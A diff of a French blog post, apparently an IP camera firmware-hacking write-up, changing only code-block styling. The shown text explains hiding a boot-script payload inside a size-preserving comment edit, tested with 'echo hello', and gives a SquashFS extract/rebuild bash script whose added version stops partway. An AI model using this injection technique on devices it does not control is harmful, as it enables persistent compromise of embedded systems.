@@ -251,15 +251,15 @@
 <p><img src="/images/camera/firmware_boot_script.png" alt=""></p>
 <p>Ce script contient des commentaires, parfait pour y dissimuler le payload.</p>
 <p>Le principe : on remplace une partie d&rsquo;un commentaire existant par notre commande. Une ligne commençant par <code>#</code> reste un commentaire quoi qu&rsquo;il arrive : insérer la commande au milieu de la ligne ne suffit donc pas. Il faut aussi sacrifier un caractère du commentaire pour y glisser un saut de ligne (<code>\n</code>, un seul octet), afin que la commande se retrouve sur sa propre ligne. On termine par un <code>#</code> suivi du reste des tirets pour re-commenter la fin de la ligne d&rsquo;origine. Le nombre de caractères reste identique, donc la taille du firmware aussi :</p>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic"># AVANT — commentaire d&#39;origine (44 octets)</span>
-</span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic"># mount usr file system --------------------</span>
-</span></span><span style="display:flex;"><span>/bin/mount -t squashfs /dev/mtdblock3 /mnt/usr
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic"># APRÈS — même taille exactement : un &#34;\n&#34; remplace l&#39;espace avant les tirets,</span>
-</span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic"># le payload s&#39;exécute, le reste de la ligne d&#39;origine est re-commenté</span>
-</span></span><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic"># mount usr file system</span>
-</span></span><span style="display:flex;"><span>echo hello <span style="color:#8b949e;font-style:italic">#--------</span>
-</span></span><span style="display:flex;"><span>/bin/mount -t squashfs /dev/mtdblock3 /mnt/usr
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;tab-size:4;-webkit-text-size-adjust:none"><code class="language-bash" data-lang="bash"><span style="display:flex"><span><span style="color:#8b949e;font-style:italic"># AVANT — commentaire d&#39;origine (44 octets)</span>
+</span></span><span style="display:flex"><span><span style="color:#8b949e;font-style:italic"># mount usr file system --------------------</span>
+</span></span><span style="display:flex"><span>/bin/mount -t squashfs /dev/mtdblock3 /mnt/usr
+</span></span><span style="display:flex"><span>
+</span></span><span style="display:flex"><span><span style="color:#8b949e;font-style:italic"># APRÈS — même taille exactement : un &#34;\n&#34; remplace l&#39;espace avant les tirets,</span>
+</span></span><span style="display:flex"><span><span style="color:#8b949e;font-style:italic"># le payload s&#39;exécute, le reste de la ligne d&#39;origine est re-commenté</span>
+</span></span><span style="display:flex"><span><span style="color:#8b949e;font-style:italic"># mount usr file system</span>
+</span></span><span style="display:flex"><span>echo hello <span style="color:#8b949e;font-style:italic">#--------</span>
+</span></span><span style="display:flex"><span>/bin/mount -t squashfs /dev/mtdblock3 /mnt/usr
 </span></span></code></pre></div><p>Pour valider l&rsquo;idée, j&rsquo;ai d&rsquo;abord remplacé un commentaire par une simple commande <code>echo hello</code> isolée sur sa propre ligne (le <code>#</code> final re-commentant la fin de la ligne d&rsquo;origine).</p>
 <p><img src="/images/camera/firmware_patch_hello.png" alt=""></p>
 <p>Cependant, après réécriture du firmware sur la puce et redémarrage : la caméra refuse de booter.</p>
@@ -288,95 +288,95 @@ Après modification, il faut reconstruire le SquashFS (en gardant le même forma
 <li><code>--extract</code> : extrait et décompresse le SquashFS</li>
 <li><code>--rebuild</code> : reconstruit le SquashFS modifié et le replace dans le firmware</li>
 </ul>
-<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#8b949e;font-weight:bold;font-style:italic">#!/bin/bash
-</span></span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span><span style="color:#79c0ff">FIRMWARE</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;W25Q64BV_test_reprise.BIN&#34;</span>
-</span></span><span style="display:flex;"><span><span style="color:#79c0ff">OUTPUT</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;new-firmware.bin&#34;</span>
-</span></span><span style="display:flex;"><span><span style="color:#79c0ff">SQUASHFS_OFFSET</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">2490368</span>
-</span></span><span style="display:flex;"><span><span style="color:#79c0ff">EXTRACTED_DIR</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;_</span><span style="color:#a5d6ff">${</span><span style="color:#79c0ff">FIRMWARE</span><span style="color:#a5d6ff">}</span><span style="color:#a5d6ff">.extracted&#34;</span>
-</span></span><span style="display:flex;"><span><span style="color:#79c0ff">SQUASHFS_IMG</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;new-squashfs.img&#34;</span>
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>check_deps<span style="color:#ff7b72;font-weight:bold">()</span> <span style="color:#ff7b72;font-weight:bold">{</span>
-</span></span><span style="display:flex;"><span>    <span style="color:#ff7b72">for</span> cmd in binwalk mksquashfs truncate stat dd; <span style="color:#ff7b72">do</span>
-</span></span><span style="display:flex;"><span>        command -v <span style="color:#79c0ff">$cmd</span> &gt;/dev/null 2&gt;&amp;<span style="color:#a5d6ff">1</span> <span style="color:#ff7b72;font-weight:bold">||</span> <span style="color:#ff7b72;font-weight:bold">{</span>
-</span></span><span style="display:flex;"><span>            echo <span style="color:#a5d6ff">&#34;Erreur : </span><span style="color:#79c0ff">$cmd</span><span style="color:#a5d6ff"> non installé. Installez-le avec &#39;sudo apt install </span><span style="color:#79c0ff">$cmd</span><span style="color:#a5d6ff">&#39;.&#34;</span>
-</span></span><span style="display:flex;"><span>            exit <span style="color:#a5d6ff">1</span>
-</span></span><span style="display:flex;"><span>        <span style="color:#ff7b72;font-weight:bold">}</span>
-</span></span><span style="display:flex;"><span>    <span style="color:#ff7b72">done</span>
-</span></span><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">}</span>
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>extract_firmware<span style="color:#ff7b72;font-weight:bold">()</span> <span style="color:#ff7b72;font-weight:bold">{</span>
-</span></span><span style="display:flex;"><span>    <span style="color:#ff7b72;font-weight:bold">[</span> ! -f <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$FIRMWARE</span><span style="color:#a5d6ff">&#34;</span> <span style="color:#ff7b72;font-weight:bold">]</span> <span style="color:#ff7b72;font-weight:bold">&amp;&amp;</span> <span style="color:#ff7b72;font-weight:bold">{</span> echo <span style="color:#a5d6ff">&#34;Erreur : </span><span style="color:#79c0ff">$FIRMWARE</span><span style="color:#a5d6ff"> introuvable.&#34;</span>; exit 1; <span style="color:#ff7b72;font-weight:bold">}</span>
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>    echo <span style="color:#a5d6ff">&#34;📤 Extraction de </span><span style="color:#79c0ff">$FIRMWARE</span><span style="color:#a5d6ff">...&#34;</span>
-</span></span><span style="display:flex;"><span>    binwalk -e --run-as<span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#79c0ff">$USER</span> <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$FIRMWARE</span><span style="color:#a5d6ff">&#34;</span>
-</span></span><span style="display:flex;"><span>    <span style="color:#ff7b72;font-weight:bold">[</span> ! -d <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$EXTRACTED_DIR</span><span style="color:#a5d6ff">&#34;</span> <span style="color:#ff7b72;font-weight:bold">]</span> <span style="color:#ff7b72;font-weight:bold">&amp;&amp;</span> <span style="color:#ff7b72;font-weight:bold">{</span> echo <span style="color:#a5d6ff">&#34;Erreur : Dossier </span><span style="color:#79c0ff">$EXTRACTED_DIR</span><span style="color:#a5d6ff"> non trouvé.&#34;</span>; exit 1; <span style="color:#ff7b72;font-weight:bold">}</span>
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>    echo <span style="color:#a5d6ff">&#34;✅ Extraction terminée. Modifiez les fichiers dans </span><span style="color:#79c0ff">$EXTRACTED_DIR</span><span style="color:#a5d6ff">/squashfs-root&#34;</span>
-</span></span><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">}</span>
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>rebuild_firmware<span style="color:#ff7b72;font-weight:bold">()</span> <span style="color:#ff7b72;font-weight:bold">{</span>
-</span></span><span style="display:flex;"><span>    <span style="color:#79c0ff">ROOTFS_PATH</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$EXTRACTED_DIR</span><span style="color:#a5d6ff">/squashfs-root&#34;</span>
-</span></span><span style="display:flex;"><span>    <span style="color:#ff7b72;font-weight:bold">[</span> ! -d <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$ROOTFS_PATH</span><span style="color:#a5d6ff">&#34;</span> <span style="color:#ff7b72;font-weight:bold">]</span> <span style="color:#ff7b72;font-weight:bold">&amp;&amp;</span> <span style="color:#ff7b72;font-weight:bold">{</span> echo <span style="color:#a5d6ff">&#34;Erreur : </span><span style="color:#79c0ff">$ROOTFS_PATH</span><span style="color:#a5d6ff"> introuvable.&#34;</span>; exit 1; <span style="color:#ff7b72;font-weight:bold">}</span>
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>    echo <span style="color:#a5d6ff">&#34;🔧 Reconstruction SquashFS...&#34;</span>
-</span></span><span style="display:flex;"><span>    mksquashfs <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$ROOTFS_PATH</span><span style="color:#a5d6ff">&#34;</span> <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$SQUASHFS_IMG</span><span style="color:#a5d6ff">&#34;</span> -comp xz -noappend &gt; /dev/null <span style="color:#ff7b72;font-weight:bold">||</span> <span style="color:#ff7b72;font-weight:bold">{</span>
-</span></span><span style="display:flex;"><span>        echo <span style="color:#a5d6ff">&#34;Erreur lors de la reconstruction de SquashFS.&#34;</span>
-</span></span><span style="display:flex;"><span>        exit <span style="color:#a5d6ff">1</span>
-</span></span><span style="display:flex;"><span>    <span style="color:#ff7b72;font-weight:bold">}</span>
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>    echo <span style="color:#a5d6ff">&#34;📦 Reconstruction du firmware final dans le dossier courant...&#34;</span>
-</span></span><span style="display:flex;"><span>    cp <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$FIRMWARE</span><span style="color:#a5d6ff">&#34;</span> <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$OUTPUT</span><span style="color:#a5d6ff">&#34;</span> <span style="color:#ff7b72;font-weight:bold">||</span> <span style="color:#ff7b72;font-weight:bold">{</span>
-</span></span><span style="display:flex;"><span>        echo <span style="color:#a5d6ff">&#34;Erreur : impossible de copier </span><span style="color:#79c0ff">$FIRMWARE</span><span style="color:#a5d6ff">.&#34;</span>
-</span></span><span style="display:flex;"><span>        exit <span style="color:#a5d6ff">1</span>
-</span></span><span style="display:flex;"><span>    <span style="color:#ff7b72;font-weight:bold">}</span>
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>    dd <span style="color:#ff7b72">if</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$SQUASHFS_IMG</span><span style="color:#a5d6ff">&#34;</span> <span style="color:#79c0ff">of</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$OUTPUT</span><span style="color:#a5d6ff">&#34;</span> <span style="color:#79c0ff">bs</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">1</span> <span style="color:#79c0ff">seek</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#79c0ff">$SQUASHFS_OFFSET</span> <span style="color:#79c0ff">conv</span><span style="color:#ff7b72;font-weight:bold">=</span>notrunc <span style="color:#79c0ff">status</span><span style="color:#ff7b72;font-weight:bold">=</span>none <span style="color:#ff7b72;font-weight:bold">||</span> <span style="color:#ff7b72;font-weight:bold">{</span>
-</span></span><span style="display:flex;"><span>        echo <span style="color:#a5d6ff">&#34;Erreur lors de l&#39;intégration de SquashFS.&#34;</span>
-</span></span><span style="display:flex;"><span>        exit <span style="color:#a5d6ff">1</span>
-</span></span><span style="display:flex;"><span>    <span style="color:#ff7b72;font-weight:bold">}</span>
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>    <span style="color:#79c0ff">ORIGINAL_SIZE</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#ff7b72">$(</span>stat -c%s <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$FIRMWARE</span><span style="color:#a5d6ff">&#34;</span><span style="color:#ff7b72">)</span>
-</span></span><span style="display:flex;"><span>    <span style="color:#79c0ff">FINAL_SIZE</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#ff7b72">$(</span>stat -c%s <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$OUTPUT</span><span style="color:#a5d6ff">&#34;</span><span style="color:#ff7b72">)</span>
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>    <span style="color:#ff7b72">if</span> <span style="color:#ff7b72;font-weight:bold">[</span> <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$FINAL_SIZE</span><span style="color:#a5d6ff">&#34;</span> -lt <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$ORIGINAL_SIZE</span><span style="color:#a5d6ff">&#34;</span> <span style="color:#ff7b72;font-weight:bold">]</span>; <span style="color:#ff7b72">then</span>
-</span></span><span style="display:flex;"><span>        echo <span style="color:#a5d6ff">&#34;📏 Padding : Ajustement à </span><span style="color:#79c0ff">$ORIGINAL_SIZE</span><span style="color:#a5d6ff"> octets...&#34;</span>
-</span></span><span style="display:flex;"><span>        truncate -s <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$ORIGINAL_SIZE</span><span style="color:#a5d6ff">&#34;</span> <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$OUTPUT</span><span style="color:#a5d6ff">&#34;</span>
-</span></span><span style="display:flex;"><span>    <span style="color:#ff7b72">elif</span> <span style="color:#ff7b72;font-weight:bold">[</span> <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$FINAL_SIZE</span><span style="color:#a5d6ff">&#34;</span> -gt <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$ORIGINAL_SIZE</span><span style="color:#a5d6ff">&#34;</span> <span style="color:#ff7b72;font-weight:bold">]</span>; <span style="color:#ff7b72">then</span>
-</span></span><span style="display:flex;"><span>        echo <span style="color:#a5d6ff">&#34;⚠️ Erreur : Le firmware reconstruit dépasse la taille originale.&#34;</span>
-</span></span><span style="display:flex;"><span>        rm <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$OUTPUT</span><span style="color:#a5d6ff">&#34;</span>
-</span></span><span style="display:flex;"><span>        exit <span style="color:#a5d6ff">1</span>
-</span></span><span style="display:flex;"><span>    <span style="color:#ff7b72">fi</span>
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>    echo <span style="color:#a5d6ff">&#34;✅ Nouveau firmware généré : </span><span style="color:#79c0ff">$OUTPUT</span><span style="color:#a5d6ff"> (taille : </span><span style="color:#79c0ff">$ORIGINAL_SIZE</span><span style="color:#a5d6ff"> octets)&#34;</span>
-</span></span><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">}</span>
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>usage<span style="color:#ff7b72;font-weight:bold">()</span> <span style="color:#ff7b72;font-weight:bold">{</span>
-</span></span><span style="display:flex;"><span>    echo <span style="color:#a5d6ff">&#34;Usage : </span><span style="color:#79c0ff">$0</span><span style="color:#a5d6ff"> [--extract | --rebuild]&#34;</span>
-</span></span><span style="display:flex;"><span>    exit <span style="color:#a5d6ff">1</span>
-</span></span><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">}</span>
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span>check_deps
-</span></span><span style="display:flex;"><span>
-</span></span><span style="display:flex;"><span><span style="color:#ff7b72">case</span> <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$1</span><span style="color:#a5d6ff">&#34;</span> in
-</span></span><span style="display:flex;"><span>    --extract<span style="color:#ff7b72;font-weight:bold">)</span>
-</span></span><span style="display:flex;"><span>        extract_firmware
-</span></span><span style="display:flex;"><span>        ;;
-</span></span><span style="display:flex;"><span>    --rebuild<span style="color:#ff7b72;font-weight:bold">)</span>
-</span></span><span style="display:flex;"><span>        rebuild_firmware
-</span></span><span style="display:flex;"><span>        ;;
-</span></span><span style="display:flex;"><span>    *<span style="color:#ff7b72;font-weight:bold">)</span>
-</span></span><span style="display:flex;"><span>        usage
-</span></span><span style="display:flex;"><span>        ;;
-</span></span><span style="display:flex;"><span><span style="color:#ff7b72">esac</span>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;tab-size:4;-webkit-text-size-adjust:none"><code class="language-bash" data-lang="bash"><span style="display:flex"><span><span style="color:#8b949e;font-weight:bold;font-style:italic">#!/bin/bash
+</span></span></span><span style="display:flex"><span>
+</span></span><span style="display:flex"><span><span style="color:#79c0ff">FIRMWARE</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;W25Q64BV_test_reprise.BIN&#34;</span>
+</span></span><span style="display:flex"><span><span style="color:#79c0ff">OUTPUT</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;new-firmware.bin&#34;</span>
+</span></span><span style="display:flex"><span><span style="color:#79c0ff">SQUASHFS_OFFSET</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">2490368</span>
+</span></span><span style="display:flex"><span><span style="color:#79c0ff">EXTRACTED_DIR</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;_</span><span style="color:#a5d6ff">${</span><span style="color:#79c0ff">FIRMWARE</span><span style="color:#a5d6ff">}</span><span style="color:#a5d6ff">.extracted&#34;</span>
+</span></span><span style="display:flex"><span><span style="color:#79c0ff">SQUASHFS_IMG</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;new-squashfs.img&#34;</span>
+</span></span><span style="display:flex"><span>
+</span></span><span style="display:flex"><span>check_deps<span style="color:#ff7b72;font-weight:bold">()</span> <span style="color:#ff7b72;font-weight:bold">{</span>
+</span></span><span style="display:flex"><span>    <span style="color:#ff7b72">for</span> cmd in binwalk mksquashfs truncate stat dd; <span style="color:#ff7b72">do</span>
+</span></span><span style="display:flex"><span>        command -v <span style="color:#79c0ff">$cmd</span> &gt;/dev/null 2&gt;&amp;<span style="color:#a5d6ff">1</span> <span style="color:#ff7b72;font-weight:bold">||</span> <span style="color:#ff7b72;font-weight:bold">{</span>
+</span></span><span style="display:flex"><span>            echo <span style="color:#a5d6ff">&#34;Erreur : </span><span style="color:#79c0ff">$cmd</span><span style="color:#a5d6ff"> non installé. Installez-le avec &#39;sudo apt install </span><span style="color:#79c0ff">$cmd</span><span style="color:#a5d6ff">&#39;.&#34;</span>
+</span></span><span style="display:flex"><span>            exit <span style="color:#a5d6ff">1</span>
+</span></span><span style="display:flex"><span>        <span style="color:#ff7b72;font-weight:bold">}</span>
+</span></span><span style="display:flex"><span>    <span style="color:#ff7b72">done</span>
+</span></span><span style="display:flex"><span><span style="color:#ff7b72;font-weight:bold">}</span>
+</span></span><span style="display:flex"><span>
+</span></span><span style="display:flex"><span>extract_firmware<span style="color:#ff7b72;font-weight:bold">()</span> <span style="color:#ff7b72;font-weight:bold">{</span>
+</span></span><span style="display:flex"><span>    <span style="color:#ff7b72;font-weight:bold">[</span> ! -f <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$FIRMWARE</span><span style="color:#a5d6ff">&#34;</span> <span style="color:#ff7b72;font-weight:bold">]</span> <span style="color:#ff7b72;font-weight:bold">&amp;&amp;</span> <span style="color:#ff7b72;font-weight:bold">{</span> echo <span style="color:#a5d6ff">&#34;Erreur : </span><span style="color:#79c0ff">$FIRMWARE</span><span style="color:#a5d6ff"> introuvable.&#34;</span>; exit 1; <span style="color:#ff7b72;font-weight:bold">}</span>
+</span></span><span style="display:flex"><span>
+</span></span><span style="display:flex"><span>    echo <span style="color:#a5d6ff">&#34;📤 Extraction de </span><span style="color:#79c0ff">$FIRMWARE</span><span style="color:#a5d6ff">...&#34;</span>
+</span></span><span style="display:flex"><span>    binwalk -e --run-as<span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#79c0ff">$USER</span> <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$FIRMWARE</span><span style="color:#a5d6ff">&#34;</span>
+</span></span><span style="display:flex"><span>    <span style="color:#ff7b72;font-weight:bold">[</span> ! -d <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$EXTRACTED_DIR</span><span style="color:#a5d6ff">&#34;</span> <span style="color:#ff7b72;font-weight:bold">]</span> <span style="color:#ff7b72;font-weight:bold">&amp;&amp;</span> <span style="color:#ff7b72;font-weight:bold">{</span> echo <span style="color:#a5d6ff">&#34;Erreur : Dossier </span><span style="color:#79c0ff">$EXTRACTED_DIR</span><span style="color:#a5d6ff"> non trouvé.&#34;</span>; exit 1; <span style="color:#ff7b72;font-weight:bold">}</span>
+</span></span><span style="display:flex"><span>
+</span></span><span style="display:flex"><span>    echo <span style="color:#a5d6ff">&#34;✅ Extraction terminée. Modifiez les fichiers dans </span><span style="color:#79c0ff">$EXTRACTED_DIR</span><span style="color:#a5d6ff">/squashfs-root&#34;</span>
+</span></span><span style="display:flex"><span><span style="color:#ff7b72;font-weight:bold">}</span>
+</span></span><span style="display:flex"><span>
+</span></span><span style="display:flex"><span>rebuild_firmware<span style="color:#ff7b72;font-weight:bold">()</span> <span style="color:#ff7b72;font-weight:bold">{</span>
+</span></span><span style="display:flex"><span>    <span style="color:#79c0ff">ROOTFS_PATH</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$EXTRACTED_DIR</span><span style="color:#a5d6ff">/squashfs-root&#34;</span>
+</span></span><span style="display:flex"><span>    <span style="color:#ff7b72;font-weight:bold">[</span> ! -d <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$ROOTFS_PATH</span><span style="color:#a5d6ff">&#34;</span> <span style="color:#ff7b72;font-weight:bold">]</span> <span style="color:#ff7b72;font-weight:bold">&amp;&amp;</span> <span style="color:#ff7b72;font-weight:bold">{</span> echo <span style="color:#a5d6ff">&#34;Erreur : </span><span style="color:#79c0ff">$ROOTFS_PATH</span><span style="color:#a5d6ff"> introuvable.&#34;</span>; exit 1; <span style="color:#ff7b72;font-weight:bold">}</span>
+</span></span><span style="display:flex"><span>
+</span></span><span style="display:flex"><span>    echo <span style="color:#a5d6ff">&#34;🔧 Reconstruction SquashFS...&#34;</span>
+</span></span><span style="display:flex"><span>    mksquashfs <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$ROOTFS_PATH</span><span style="color:#a5d6ff">&#34;</span> <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$SQUASHFS_IMG</span><span style="color:#a5d6ff">&#34;</span> -comp xz -noappend &gt; /dev/null <span style="color:#ff7b72;font-weight:bold">||</span> <span style="color:#ff7b72;font-weight:bold">{</span>
+</span></span><span style="display:flex"><span>        echo <span style="color:#a5d6ff">&#34;Erreur lors de la reconstruction de SquashFS.&#34;</span>
+</span></span><span style="display:flex"><span>        exit <span style="color:#a5d6ff">1</span>
+</span></span><span style="display:flex"><span>    <span style="color:#ff7b72;font-weight:bold">}</span>
+</span></span><span style="display:flex"><span>
+</span></span><span style="display:flex"><span>    echo <span style="color:#a5d6ff">&#34;📦 Reconstruction du firmware final dans le dossier courant...&#34;</span>
+</span></span><span style="display:flex"><span>    cp <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$FIRMWARE</span><span style="color:#a5d6ff">&#34;</span> <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$OUTPUT</span><span style="color:#a5d6ff">&#34;</span> <span style="color:#ff7b72;font-weight:bold">||</span> <span style="color:#ff7b72;font-weight:bold">{</span>
+</span></span><span style="display:flex"><span>        echo <span style="color:#a5d6ff">&#34;Erreur : impossible de copier </span><span style="color:#79c0ff">$FIRMWARE</span><span style="color:#a5d6ff">.&#34;</span>
+</span></span><span style="display:flex"><span>        exit <span style="color:#a5d6ff">1</span>
+</span></span><span style="display:flex"><span>    <span style="color:#ff7b72;font-weight:bold">}</span>
+</span></span><span style="display:flex"><span>
+</span></span><span style="display:flex"><span>    dd <span style="color:#ff7b72">if</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$SQUASHFS_IMG</span><span style="color:#a5d6ff">&#34;</span> <span style="color:#79c0ff">of</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$OUTPUT</span><span style="color:#a5d6ff">&#34;</span> <span style="color:#79c0ff">bs</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">1</span> <span style="color:#79c0ff">seek</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#79c0ff">$SQUASHFS_OFFSET</span> <span style="color:#79c0ff">conv</span><span style="color:#ff7b72;font-weight:bold">=</span>notrunc <span style="color:#79c0ff">status</span><span style="color:#ff7b72;font-weight:bold">=</span>none <span style="color:#ff7b72;font-weight:bold">||</span> <span style="color:#ff7b72;font-weight:bold">{</span>
+</span></span><span style="display:flex"><span>        echo <span style="color:#a5d6ff">&#34;Erreur lors de l&#39;intégration de SquashFS.&#34;</span>
+</span></span><span style="display:flex"><span>        exit <span style="color:#a5d6ff">1</span>
+</span></span><span style="display:flex"><span>    <span style="color:#ff7b72;font-weight:bold">}</span>
+</span></span><span style="display:flex"><span>
+</span></span><span style="display:flex"><span>    <span style="color:#79c0ff">ORIGINAL_SIZE</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#ff7b72">$(</span>stat -c%s <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$FIRMWARE</span><span style="color:#a5d6ff">&#34;</span><span style="color:#ff7b72">)</span>
+</span></span><span style="display:flex"><span>    <span style="color:#79c0ff">FINAL_SIZE</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#ff7b72">$(</span>stat -c%s <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$OUTPUT</span><span style="color:#a5d6ff">&#34;</span><span style="color:#ff7b72">)</span>
+</span></span><span style="display:flex"><span>
+</span></span><span style="display:flex"><span>    <span style="color:#ff7b72">if</span> <span style="color:#ff7b72;font-weight:bold">[</span> <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$FINAL_SIZE</span><span style="color:#a5d6ff">&#34;</span> -lt <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$ORIGINAL_SIZE</span><span style="color:#a5d6ff">&#34;</span> <span style="color:#ff7b72;font-weight:bold">]</span>; <span style="color:#ff7b72">then</span>
+</span></span><span style="display:flex"><span>        echo <span style="color:#a5d6ff">&#34;📏 Padding : Ajustement à </span><span style="color:#79c0ff">$ORIGINAL_SIZE</span><span style="color:#a5d6ff"> octets...&#34;</span>
+</span></span><span style="display:flex"><span>        truncate -s <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$ORIGINAL_SIZE</span><span style="color:#a5d6ff">&#34;</span> <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$OUTPUT</span><span style="color:#a5d6ff">&#34;</span>
+</span></span><span style="display:flex"><span>    <span style="color:#ff7b72">elif</span> <span style="color:#ff7b72;font-weight:bold">[</span> <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$FINAL_SIZE</span><span style="color:#a5d6ff">&#34;</span> -gt <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$ORIGINAL_SIZE</span><span style="color:#a5d6ff">&#34;</span> <span style="color:#ff7b72;font-weight:bold">]</span>; <span style="color:#ff7b72">then</span>
+</span></span><span style="display:flex"><span>        echo <span style="color:#a5d6ff">&#34;⚠️ Erreur : Le firmware reconstruit dépasse la taille originale.&#34;</span>
+</span></span><span style="display:flex"><span>        rm <span style="color:#a5d6ff">&#34;</span><span style="color:#79c0ff">$OUTPUT</span><span style="color:#a5d6ff">&#34;</span>
+</span></span><span style="display:flex"><span>        exit <span style="color:#a5d6ff">1</span>
+</span></span><span style="display:flex"><span>    <span style="color:#ff7b72">fi</span>
+</span></span><span style="display:flex"><span>
+</span></span><span style="display:flex"><span>    echo <span style="color:#a5d6ff">&#34;✅ Nouveau firmware généré : </span><span style="color:#79c0ff">$OUTPUT</span><span style="color:#a5d6ff"> (taille : </span><span style="color:#79c0ff">$ORIGINAL_SIZE</span><span style="color:#a5d6ff"> octets)&#34;</span>
+</span></span><span style="display:flex"><span><span style="color:#ff7b72;font-weight:bold">}</span>
+</span></span><span style="display:flex"><span>
